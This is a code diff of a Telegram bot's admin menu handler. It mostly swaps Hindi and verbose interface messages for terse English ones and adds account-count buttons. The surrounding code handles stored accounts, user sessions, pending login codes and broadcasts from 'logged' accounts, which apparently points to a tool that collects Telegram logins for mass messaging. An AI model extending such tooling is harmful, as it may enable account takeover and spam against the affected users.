+            await safe_send(chat_id, "Stopped.", admin_menu(), edit_event=event)
         elif data == "bcnl_cancel":
             STATE["bc_nonlogged_capture"] = False
             broadcast_config["nonlogged"] = []
@@ -1297,13 +1119,13 @@ async def cb(event):
             await event.answer("Cleared", alert=True)
         elif data == "bcnl_show":
             msgs = broadcast_config.get("nonlogged", [])
-            await event.answer(f"{len(msgs)} messages" if msgs else "Empty", alert=True)
+            await event.answer(f"**{len(msgs)} messages**" if msgs else "Empty", alert=True)
 
         elif data == "bc_logged":
             await event.answer()
             await safe_send(
                 chat_id,
-                f"✅ **Logged Broadcast**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('logged', []))}`",
+                f"✅ Logged — Queue: `{len(broadcast_config.get('logged', []))}`",
                 bc_logged_menu(),
                 edit_event=event,
             )
@@ -1312,7 +1134,7 @@ async def cb(event):
             await event.answer("Send")
             await safe_send(
                 chat_id,
-                "📥 Text / Photo / Video भेजें।",
+                "📥 Send text/photo/video.",
                 [[Button.inline("▶️ Start Now", b"bclg_start")], [Button.inline("❌ Cancel", b"bclg_cancel")]],
                 edit_event=event,
             )
@@ -1323,11 +1145,11 @@ async def cb(event):
             broadcast_state["logged_active"] = True
             broadcast_state["logged_next"] = time.time() + 3
             await event.answer("Started", alert=True)
-            await safe_send(chat_id, "▶️ Logged broadcast started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+            await safe_send(chat_id, "▶️ Started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
         elif data == "bclg_stop":
             broadcast_state["logged_active"] = False
             await event.answer("Stopped", alert=True)
-            await safe_send(chat_id, "⏹ Stopped.", admin_menu(), edit_event=event)
+            await safe_send(chat_id, "Stopped.", admin_menu(), edit_event=event)
         elif data == "bclg_cancel":
             STATE["bc_logged_capture"] = False
             broadcast_config["logged"] = []
@@ -1340,14 +1162,14 @@ async def cb(event):
             await event.answer("Cleared", alert=True)
         elif data == "bclg_show":
             msgs = broadcast_config.get("logged", [])
-            await event.answer(f"{len(msgs)} messages" if msgs else "Empty", alert=True)
+            await event.answer(f"**{len(msgs)} messages**" if msgs else "Empty", alert=True)
 
         elif data == "menu_share":
             await event.answer()
             rendered = render_share_message()
             await safe_send(
                 chat_id,
-                f"🔗 **SHARE MESSAGE** (`@{get_bot_username() or '?'}`)\n━━━━━━━━━━━━━━━━━━━━\n{rendered}",
+                f"🔗 Share (Bot: @{get_bot_username() or '?'})\n\n**Current:**\n{rendered}",
                 share_menu(),
                 edit_event=event,
             )
@@ -1356,7 +1178,7 @@ async def cb(event):
             await event.answer()
             await safe_send(
                 chat_id,
-                "✏️ नया share message भेजें (`{bot}` का इस्तेमाल कर सकते हैं):",
+                "✏️ Send new share message.\n\nUse `{bot}` as placeholder.",
                 [[Button.inline("⬅️ Back", b"menu_share")]],
                 edit_event=event,
             )
@@ -1364,32 +1186,47 @@ async def cb(event):
             share_config["message"] = DEFAULT_SHARE_MSG
             save_share_config(share_config)
             await event.answer("Reset", alert=True)
-            await safe_send(chat_id, "✅ Share message reset.", share_menu(), edit_event=event)
+            await safe_send(chat_id, "✅", share_menu(), edit_event=event)
         elif data == "sh_preview":
             await event.answer("Sent")
             await bot.send_message(chat_id, render_share_message())
 
+        elif data == "menu_expired":
+            accounts = load_accounts()
+            prem = [a for a in accounts if a.get("is_premium")]
+            await event.answer()
+            await safe_send(
+                chat_id,
+                f"👹 Premium: `{len(prem)}`\n📦 Total: `{len(accounts)}`",
+                [[Button.inline("⬅️ Back", b"menu_home")]],
+                edit_event=event,
+            )
         elif data == "menu_toggle_expired":
             AUTO_DELETE_EXPIRED = not AUTO_DELETE_EXPIRED
             await event.answer(f"{'ON' if AUTO_DELETE_EXPIRED else 'OFF'}", alert=True)
-            await safe_send(chat_id, format_admin_home_text(), admin_menu(), edit_event=event)
+            await safe_send(
+                chat_id,
+                f"🗑 Auto-Del: **{'ON' if AUTO_DELETE_EXPIRED else 'OFF'}**",
+                admin_menu(),
+                edit_event=event,
+            )
         elif data == "menu_timer":
             STATE["awaiting_timer"] = True
             await event.answer()
             await safe_send(
                 chat_id,
-                f"⏱ **TIMER INTERVAL**\n━━━━━━━━━━━━━━━━━━━━\nCurrent: `{timer_value}s`\nनया समय (सेकंड में, कम से कम 5) भेजें:",
+                f"⏱ Current: `{timer_value}s`\nSend number.",
                 [[Button.inline("⬅️ Back", b"menu_home")]],
                 edit_event=event,
             )
+        elif data == "menu_users":
+            await event.answer(f"Total: {len(users)}", alert=True)
         elif data == "menu_stats":
-            accounts = load_accounts()
-            prem = sum(1 for a in accounts if a.get("is_premium"))
             with _sessions_lock:
                 ns = len(user_sessions)
                 npc = len(pending_codes)
             await event.answer(
-                f"Accounts: {len(accounts)} (Premium: {prem})\nUsers: {len(users)}\nSessions: {ns}\nPending: {npc}",
+                f"Users: {len(users)}\nAccounts: {len(load_accounts())}\nSessions: {ns}\nPending: {npc}",
                 alert=True,
             )
         else:
@@ -1430,7 +1267,7 @@ async def capture(event):
         phone = format_phone(raw)
         digits = ''.join(filter(str.isdigit, raw))
         if len(digits) < 7:
-            return await event.respond("❌ Invalid number.")
+            return await event.respond("❌ Invalid.")
         STATE["awaiting_reset_number"] = False
         try:
             result = reset_phone_number(phone, reset_by="owner_specific")
